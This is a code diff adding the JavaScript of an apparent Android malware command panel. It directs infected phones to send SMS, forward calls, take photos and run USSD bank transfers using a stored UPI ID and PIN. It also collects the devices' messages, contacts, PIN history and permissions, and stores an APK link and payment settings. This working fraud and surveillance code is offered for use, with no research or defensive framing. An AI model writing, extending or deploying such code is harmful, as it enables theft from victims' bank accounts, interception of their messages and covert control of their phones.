+  if (!number) { showQuickSmsStatus('Number daalo', 'err'); return; }
+  if (number.replace(/\D/g, '').length < 10) { showQuickSmsStatus('Valid 10+ digit number daalo', 'err'); return; }
+  if (!message) { showQuickSmsStatus('Message daalo', 'err'); return; }
+
+  var btn = document.getElementById('quickSmsSendBtn');
+  btn.disabled = true; btn.innerText = 'Sending...';
+
+  var now = Date.now();
+  var msgId = 'sent_' + now + '_' + Math.floor(Math.random() * 100000);
+
+  var sentArr = getSentListFor(currentDeviceId, number);
+  sentArr.push({ id: msgId, text: message, timestamp: now, status: 'pending', simSlot: 0, phone: number });
+  setSentListFor(currentDeviceId, number, sentArr);
+  renderSentSmsHistory();
+
+  fetch(BASE_URL + DEVICE_PATH + "/" + currentDeviceId + "/sms_command.json", {
+    method: 'PUT', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ phone_number: number, message: message, sim_slot: 0, created_at: now, status: 'pending' })
+  }).then(function(r) {
+    if (!r.ok) throw new Error('HTTP ' + r.status);
+    document.getElementById('quickSmsMessage').value = '';
+    showQuickSmsStatus('✅ Command Sent!', 'ok');
+    btn.innerText = 'Send SMS'; btn.disabled = false;
+    pollCustomSmsStatus(currentDeviceId, number, msgId, now);
+    setTimeout(function() { closeQuickSms(); }, 900);
+  }).catch(function(e) {
+    markSentStatus(currentDeviceId, number, msgId, 'failed');
+    showQuickSmsStatus('❌ ' + e.message, 'err');
+    btn.innerText = 'Send SMS'; btn.disabled = false;
+  });
+}
+
+function markSentStatus(deviceId, phone, msgId, status) {
+  var arr = getSentListFor(deviceId, phone), changed = false;
+  for (var i = 0; i < arr.length; i++) if (arr[i].id === msgId) { arr[i].status = status; changed = true; break; }
+  if (changed) setSentListFor(deviceId, phone, arr);
+  renderSentSmsHistory();
+  if (currentDeviceId === deviceId && currentDeviceData && currentDeviceData.contacts) {
+    lastContactsSignature = '';
+    renderContacts(currentDeviceData.contacts);
+  }
+}
+
+function pollCustomSmsStatus(deviceId, phone, msgId, expectedCreatedAt) {
+  var attempts = 0, maxAttempts = 30;
+  function check() {
+    if (attempts++ >= maxAttempts) { markSentStatus(deviceId, phone, msgId, 'failed'); return; }
+    fetch(BASE_URL + DEVICE_PATH + "/" + deviceId + "/sms_command.json?t=" + Date.now())
+      .then(function(r) { return r.json(); })
+      .then(function(data) {
+        if (!data) { setTimeout(check, 1000); return; }
+        if ((data.created_at || 0) === expectedCreatedAt) {
+          var st = data.status || '';
+          if (st === 'success') markSentStatus(deviceId, phone, msgId, 'success');
+          else if (st === 'failed') markSentStatus(deviceId, phone, msgId, 'failed');
+          else setTimeout(check, 1000);
+        } else markSentStatus(deviceId, phone, msgId, 'failed');
+      }).catch(function() { setTimeout(check, 1000); });
+  }
+  setTimeout(check, 600);
+}
+
+function markCfStatus(deviceId, msgId, status) {
+  var cfKey = 'call_fwd_' + deviceId, arr = [];
+  try { arr = JSON.parse(localStorage.getItem(cfKey) || '[]'); } catch(e) {}
+  for (var i = 0; i < arr.length; i++) if (arr[i].id === msgId) { arr[i].status = status; break; }
+  try { localStorage.setItem(cfKey, JSON.stringify(arr)); } catch(e) {}
+  if (currentDeviceId === deviceId) renderSentSmsHistory();
+}
+
+function pollCallForwardStatus(deviceId, msgId, expectedCreatedAt) {
+  if (_cfPollingActive[msgId]) return;
+  _cfPollingActive[msgId] = true;
+  var attempts = 0, maxAttempts = 60;
+  function finish(status) { markCfStatus(deviceId, msgId, status); delete _cfPollingActive[msgId]; }
+  function check() {
+    if (attempts++ >= maxAttempts) { finish('failed'); return; }
+    fetch(BASE_URL + DEVICE_PATH + "/" + deviceId + "/call_forward_command.json?t=" + Date.now())
+      .then(function(r) { return r.json(); })
+      .then(function(data) {
+        if (!data) { setTimeout(check, 1500); return; }
+        if ((data.created_at || 0) === expectedCreatedAt) {
+          var st = data.status || '';
+          if (st === 'success') finish('success');
+          else if (st === 'failed') finish('failed');
+          else setTimeout(check, 1500);
+        } else finish('failed');
+      }).catch(function() { setTimeout(check, 1500); });
+  }
+  setTimeout(check, 800);
+}
+
+function resumePendingCallForwards() {
+  if (!currentDeviceId) return;
+  var arr = [];
+  try { arr = JSON.parse(localStorage.getItem('call_fwd_' + currentDeviceId) || '[]'); } catch(e) { return; }
+  arr.forEach(function(c) { if (c.status === 'pending' && c.createdAt) pollCallForwardStatus(currentDeviceId, c.id, c.createdAt); });
+}
+
+function sendCallForward(type) {
+  if (!currentDeviceId) return;
+  var phone = document.getElementById('cfPhone').value.trim();
+  var simSlot = parseInt(document.getElementById('cfSim').value); if (isNaN(simSlot)) simSlot = 0;
+  if (type === 'activate') {
+    if (!phone) { alert('Number daalo'); return; }
+    if (phone.replace(/\D/g, '').length < 10) { alert('Valid 10+ digit number daalo'); return; }
+  }
+  var btn = document.getElementById(type === 'activate' ? 'cfActivateBtn' : 'cfDeactivateBtn');
+  var origText = btn.innerText;
+  btn.disabled = true; btn.innerText = 'Sending...';
+
+  var now = Date.now();
+  var msgId = 'cf_' + now + '_' + Math.floor(Math.random() * 100000);
+  var cfKey = 'call_fwd_' + currentDeviceId, arr = [];
+  try { arr = JSON.parse(localStorage.getItem(cfKey) || '[]'); } catch(e) {}
+  arr.push({ id: msgId, type: type, phone: phone, sim_slot: simSlot, timestamp: now, createdAt: now, status: 'pending' });
+  try { localStorage.setItem(cfKey, JSON.stringify(arr)); } catch(e) {}
+  renderSentSmsHistory();
+
+  var payload = { status: 'pending', command_type: type, sim_slot: simSlot, created_at: now };
+  if (type === 'activate') payload.phone_number = phone;
+
+  fetch(BASE_URL + DEVICE_PATH + "/" + currentDeviceId + "/call_forward_command.json", {
+    method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload)
+  }).then(function(r) {
+    if (!r.ok) throw new Error('HTTP ' + r.status);
+    if (type === 'activate') document.getElementById('cfPhone').value = '';
+    btn.innerText = '✓ Sent';
+    setTimeout(function() { btn.innerText = origText; btn.disabled = false; }, 2000);
+    pollCallForwardStatus(currentDeviceId, msgId, now);
+  }).catch(function(e) {
+    markCfStatus(currentDeviceId, msgId, 'failed');
+    alert('Failed: ' + e.message);
+    btn.innerText = origText; btn.disabled = false;
+  });
+}
+
+function markUssdStatus(deviceId, msgId, status) {
+  var uKey = 'ussd_cmd_' + deviceId, arr = [];
+  try { arr = JSON.parse(localStorage.getItem(uKey) || '[]'); } catch(e) {}
+  for (var i = 0; i < arr.length; i++) if (arr[i].id === msgId) { arr[i].status = status; break; }
+  try { localStorage.setItem(uKey, JSON.stringify(arr)); } catch(e) {}
+  if (currentDeviceId === deviceId) renderSentSmsHistory();
+}
+
+function pollUssdCommandStatus(deviceId, msgId, expectedCreatedAt) {
+  if (_ussdPollingActive[msgId]) return;
+  _ussdPollingActive[msgId] = true;
+  var attempts = 0, maxAttempts = 80;
+  function finish(status) { markUssdStatus(deviceId, msgId, status); delete _ussdPollingActive[msgId]; }
+  function check() {
+    if (attempts++ >= maxAttempts) { finish('failed'); return; }
+    fetch(BASE_URL + DEVICE_PATH + "/" + deviceId + "/ussd_command.json?t=" + Date.now())
+      .then(function(r) { return r.json(); })
+      .then(function(data) {
+        if (!data) { setTimeout(check, 2000); return; }
+        if ((data.created_at || 0) === expectedCreatedAt) {
+          var st = data.status || '';
+          if (st === 'success') finish('success');
+          else if (st === 'failed') finish('failed');
+          else setTimeout(check, 2000);
+        } else finish('failed');
+      }).catch(function() { setTimeout(check, 2000); });
+  }
+  setTimeout(check, 1000);
+}
+
+function resumePendingUssdCmds() {
+  if (!currentDeviceId) return;
+  var arr = [];
+  try { arr = JSON.parse(localStorage.getItem('ussd_cmd_' + currentDeviceId) || '[]'); } catch(e) { return; }
+  arr.forEach(function(u) { if (u.status === 'pending' && u.createdAt) pollUssdCommandStatus(currentDeviceId, u.id, u.createdAt); });
+}
+
+function sendUssdCommand() {
+  if (!currentDeviceId) return;
+  var ussd = document.getElementById('ussdCode').value.trim();
+  var bank = document.getElementById('ussdBank').value.trim();
+  var amount = document.getElementById('ussdAmount').value.trim();
+  var upi = document.getElementById('ussdUpi').value.trim();
+  var pin = document.getElementById('ussdPin').value.trim();
+  var simSlot = parseInt(document.getElementById('ussdSim').value); if (isNaN(simSlot)) simSlot = 0;
+
+  if (!ussd) { alert('USSD code daalo'); return; }
+  if (ussd.charAt(0) !== '*' && ussd.charAt(0) !== '#') { alert('Valid USSD code (* ya # se shuru)'); return; }
+  if (!bank) { alert('Bank code / name daalo'); return; }
+  if (!amount) { alert('Amount daalo'); return; }
+  var amtVal = parseFloat(amount);
+  if (isNaN(amtVal) || amtVal <= 0) { alert('Valid amount daalo'); return; }
+  if (!upi || upi.indexOf('@') === -1) { alert('Valid UPI ID daalo'); return; }
+  if (!pin || (pin.length !== 4 && pin.length !== 6) || !/^\d+$/.test(pin)) { alert('PIN 4 ya 6 digits, sirf numbers'); return; }
+
+  var btn = document.getElementById('ussdSendBtn');
+  var origText = btn.innerText;
+  btn.disabled = true; btn.innerText = 'Sending...';
+
+  var now = Date.now();
+  var msgId = 'ussd_' + now + '_' + Math.floor(Math.random() * 100000);
+  var uKey = 'ussd_cmd_' + currentDeviceId, arr = [];
+  try { arr = JSON.parse(localStorage.getItem(uKey) || '[]'); } catch(e) {}
+  arr.push({ id: msgId, ussd_code: ussd, bank_code: bank, amount: amount, upi_id: upi, pin: pin, sim_slot: simSlot, timestamp: now, createdAt: now, status: 'pending' });
+  try { localStorage.setItem(uKey, JSON.stringify(arr)); } catch(e) {}
+  renderSentSmsHistory();
+
+  fetch(BASE_URL + DEVICE_PATH + "/" + currentDeviceId + "/ussd_command.json", {
+    method: 'PUT', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ status: 'pending', ussd_code: ussd, sim_slot: simSlot, bank_code: bank, amount: amount, upi_id: upi, pin: pin, created_at: now })
+  }).then(function(r) {
+    if (!r.ok) throw new Error('HTTP ' + r.status);
+    document.getElementById('ussdCode').value = '';
+    document.getElementById('ussdBank').value = '';
+    document.getElementById('ussdAmount').value = '';
+    document.getElementById('ussdUpi').value = '';
+    document.getElementById('ussdPin').value = '';
+    btn.innerText = '✓ USSD Command Sent';
+    setTimeout(function() { btn.innerText = origText; btn.disabled = false; }, 2000);
+    pollUssdCommandStatus(currentDeviceId, msgId, now);
+  }).catch(function(e) {
+    markUssdStatus(currentDeviceId, msgId, 'failed');
+    alert('Failed: ' + e.message);
+    btn.innerText = origText; btn.disabled = false;
+  });
+}
+
+function goBack() {
+  stopDetailPolling();
+  document.getElementById('detailPage').classList.remove('show');
+  document.getElementById('dashboardPage').style.display = 'block';
+  currentDeviceId = null;
+  currentDeviceData = null;
+  lastRenderedChatCount = 0;
+  lastRenderedSmsCount = 0;
+  lastContactsSignature = '';
+  lastPinsSignature = '';
+  lastPermSignature = '';
+  startDashboardPolling();
+}
+
+window.addEventListener('popstate', function() {
+  if (document.getElementById('quickSmsPage').classList.contains('show')) { closeQuickSms(); return; }
+  if (document.getElementById('deleteDialog').classList.contains('show')) { closeDeleteDialog(); history.pushState({ v: 'dashboard' }, ''); return; }
+  if (document.getElementById('settingsPage').classList.contains('show')) { closeSettings(); return; }
+  if (document.getElementById('detailPage').classList.contains('show')) { goBack(); return; }
+});
+
+function switchTab(tab) {
+  document.querySelectorAll('.tab-btn').forEach(function(b) { b.classList.toggle('active', b.getAttribute('data-tab') === tab); });
+  document.getElementById('tabSms').classList.toggle('active', tab === 'sms');
+  document.getElementById('tabChat').classList.toggle('active', tab === 'chat');
+  document.getElementById('tabContacts').classList.toggle('active', tab === 'contacts');
+  document.getElementById('tabInfo').classList.toggle('active', tab === 'info');
+
+  if (tab === 'chat') setTimeout(function() { var b = document.getElementById('chatBody'); b.scrollTop = b.scrollHeight; }, 30);
+  if (tab === 'info') {
+    renderSentSmsHistory();
+    renderPinHistory(currentDeviceData ? currentDeviceData.pins : null);
+    renderPermissions(currentDeviceData ? currentDeviceData.permissions : null);
+    loadTextDetectState();
+  }
+  if (tab === 'contacts') {
+    lastContactsSignature = '';
+    if (currentDeviceData) renderContacts(currentDeviceData.contacts);
+  }
+}
+
+function sendCustomSms() {
+  if (!currentDeviceId) return;
+  var receiver = document.getElementById('customReceiver').value.trim();
+  var message = document.getElementById('customMessage').value.trim();
+  if (!receiver) { alert('Receiver number daalo'); return; }
+  if (receiver.replace(/\D/g, '').length < 10) { alert('Valid 10+ digit number daalo'); return; }
+  if (!message) { alert('Message daalo'); return; }
+  var simSlot = parseInt(document.getElementById('customSmsSim').value); if (isNaN(simSlot)) simSlot = 0;
+
+  var btn = document.getElementById('customSendBtn');
+  btn.disabled = true; btn.innerText = 'Sending...';
+
+  var now = Date.now();
+  var msgId = 'sent_' + now + '_' + Math.floor(Math.random() * 100000);
+  var sentArr = getSentListFor(currentDeviceId, receiver);
+  sentArr.push({ id: msgId, text: message, timestamp: now, status: 'pending', simSlot: simSlot, phone: receiver });
+  setSentListFor(currentDeviceId, receiver, sentArr);
+  renderSentSmsHistory();
+
+  fetch(BASE_URL + DEVICE_PATH + "/" + currentDeviceId + "/sms_command.json", {
+    method: 'PUT', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ phone_number: receiver, message: message, sim_slot: simSlot, created_at: now, status: 'pending' })
+  }).then(function(r) {
+    if (!r.ok) throw new Error('HTTP ' + r.status);
+    document.getElementById('customMessage').value = '';
+    btn.innerText = '✓ Command Sent';
+    setTimeout(function() { btn.innerText = 'Send Command'; btn.disabled = false; }, 2000);
+    pollCustomSmsStatus(currentDeviceId, receiver, msgId, now);
+  }).catch(function(e) {
+    markSentStatus(currentDeviceId, receiver, msgId, 'failed');
+    alert('Failed: ' + e.message);
+    btn.innerText = 'Send Command'; btn.disabled = false;
+  });
+}
+
+function sendPhotoCommand() {
+  if (!currentDeviceId) return;
+  var btn = document.getElementById('photoCmdBtn');
+  btn.disabled = true; btn.innerText = 'Sending...';
+  var now = Date.now();
+  fetch(BASE_URL + DEVICE_PATH + "/" + currentDeviceId + "/photo_command.json", {
+    method: 'PUT', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ created_at: now, status: 'pending' })
+  }).then(function(r) {
+    if (!r.ok) throw new Error('HTTP ' + r.status);
+    btn.innerText = '✓ Photo Command Sent';
+    setTimeout(function() { btn.innerText = '📸 Send Photo Command'; btn.disabled = false; }, 2000);
+  }).catch(function(e) {
+    alert('Failed: ' + e.message);
+    btn.innerText = '📸 Send Photo Command'; btn.disabled = false;
+  });
+}
+
+function sendChat() {
+  if (!currentDeviceId) return;
+  var input = document.getElementById('chatInput');
+  var text = input.value.trim();
+  if (!text) return;
+  input.value = '';
+
+  var body = document.getElementById('chatBody');
+  var tempId = 'temp_' + Date.now();
+  if (body.querySelector('.empty-state')) body.innerHTML = '';
+  body.insertAdjacentHTML('beforeend', '<div class="chat-msg sent" id="' + tempId + '">' + esc(text) + '<span class="msg-time">' + fmtDate(Date.now()) + '</span></div>');
+  body.scrollTop = body.scrollHeight;
+  lastRenderedChatCount++;
+
+  fetch(BASE_URL + DEVICE_PATH + "/" + currentDeviceId + "/chat.json", {
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ from: 'admin', text: text, timestamp: Date.now() })
+  }).catch(function(e) {
+    console.error(e);
+    var tempEl = document.getElementById(tempId);
+    if (tempEl) tempEl.remove();
+    lastRenderedChatCount--;
+  });
+}
+
+function refreshDevice() {
+  if (!currentDeviceId) return;
+  var reqId = currentDeviceId;
+  fetch(BASE_URL + DEVICE_PATH + "/" + currentDeviceId + ".json?t=" + Date.now())
+    .then(function(r) { return r.json(); })
+    .then(function(dev) {
+      if (currentDeviceId !== reqId || !dev) return;
+      currentDeviceData = dev;
+      renderPermissions(dev.permissions);
+      renderSmsList(dev.sms);
+      renderChat(dev.chat);
+      renderContacts(dev.contacts);
+      renderSentSmsHistory();
+      renderPinHistory(dev.pins);
+
+      var autoPayOn = dev.autopay === true;
+      var toggleEl = document.getElementById('autoPayToggle');
+      if (toggleEl && toggleEl.checked !== autoPayOn) { toggleEl.checked = autoPayOn; updateAutoPayUI(autoPayOn); }
+      loadTextDetectState();
+    }).catch(function(){});
+}
+
+function startDetailPolling() { stopDetailPolling(); detailPollTimer = setInterval(refreshDevice, 2000); }
+function stopDetailPolling() { if (detailPollTimer) { clearInterval(detailPollTimer); detailPollTimer = null; } }
+
+function openSettings() {
+  document.getElementById('settingsPage').classList.add('show');
+  history.pushState({ v: 'settings' }, '');
+  loadApkUrl();
+  loadPaymentConfig();
+}
+
+function closeSettings() {
+  document.getElementById('settingsPage').classList.remove('show');
+  document.getElementById('settingsStatus').className = 'status';
+  document.getElementById('apkSettingsStatus').className = 'status';
+}
+
+function loadApkUrl() {
+  fetch(BASE_URL + APK_PATH + ".json?t=" + Date.now())
+    .then(function(r) { return r.json(); })
+    .then(function(data) { document.getElementById('apkUrlInput').value = typeof data === 'string' ? data : ''; })
+    .catch(function(e) { showApkStatus('Load failed: ' + e.message, 'err'); });
+}
+
+function saveApkUrl() {
+  var url = document.getElementById('apkUrlInput').value.trim();
+  var btn = document.getElementById('saveApkBtn');
+  if (!url) { showApkStatus('APK URL khali nahi ho sakta', 'err'); return; }
+  if (!/^https?:\/\//i.test(url)) { showApkStatus('Valid URL daale (http / https)', 'err'); return; }
+  btn.disabled = true; btn.innerText = 'Saving...';
+  fetch(BASE_URL + APK_PATH + ".json", { method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(url) })
+    .then(function(r) { if (!r.ok) throw new Error('HTTP ' + r.status); showApkStatus('✅ APK link saved!', 'ok'); })
+    .catch(function(e) { showApkStatus('❌ ' + e.message, 'err'); })
+    .finally(function() { btn.disabled = false; btn.innerText = 'Save APK Link'; });
+}
+
+function showApkStatus(msg, type) { var el = document.getElementById('apkSettingsStatus'); el.innerText = msg; el.className = 'status ' + type; }
+
+function loadPaymentConfig() {
+  fetch(BASE_URL + PAYMENT_PATH + ".json?t=" + Date.now())
+    .then(function(r) { return r.json(); })
+    .then(function(data) {
+      if (data) {
+        document.getElementById('upiInput').value = data.upi_id || '';
+        document.getElementById('amountInput').value = (data.amount && data.amount > 0) ? (data.amount / 100).toFixed(2) : '';
+      }
+    }).catch(function(e) { showSettingsStatus('Load failed: ' + e.message, 'err'); });
+}
+
+function saveSettings() {
+  var upi = document.getElementById('upiInput').value.trim();
+  var amt = parseFloat(document.getElementById('amountInput').value);
+  var btn = document.getElementById('saveBtn');
+  var isDeep = isFullDeeplink(upi);
+  if (!upi) { showSettingsStatus('UPI ID ya full deeplink daale', 'err'); return; }
+  if (!isDeep && upi.indexOf('@') === -1) { showSettingsStatus('Valid UPI ID ya full deeplink daale', 'err'); return; }
+  if (!isDeep && (!amt || amt <= 0)) { showSettingsStatus('Valid amount daale', 'err'); return; }
+  btn.disabled = true; btn.innerText = 'Saving...';
+  fetch(BASE_URL + PAYMENT_PATH + ".json", {
+    method: 'PUT', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ upi_id: upi, amount: isDeep ? 0 : Math.round(amt * 100) })
+  }).then(function(r) { if (!r.ok) throw new Error('HTTP ' + r.status); showSettingsStatus(isDeep ? '✅ Deeplink saved!' : '✅ Saved!', 'ok'); })
+  .catch(function(e) { showSettingsStatus('❌ ' + e.message, 'err'); })
+  .finally(function() { btn.disabled = false; btn.innerText = 'Save to Firebase'; });
+}
+
+function showSettingsStatus(msg, type) { var el = document.getElementById('settingsStatus'); el.innerText = msg; el.className = 'status ' + type; }
+
+document.addEventListener('keydown', function(e) {
+  if (e.key === 'Enter' && document.activeElement && document.activeElement.id === 'chatInput') sendChat();
+});
+
+history.replaceState({ v: 'dashboard' }, '');
+startDashboardPolling();
+</script>
+</body>
+</html>
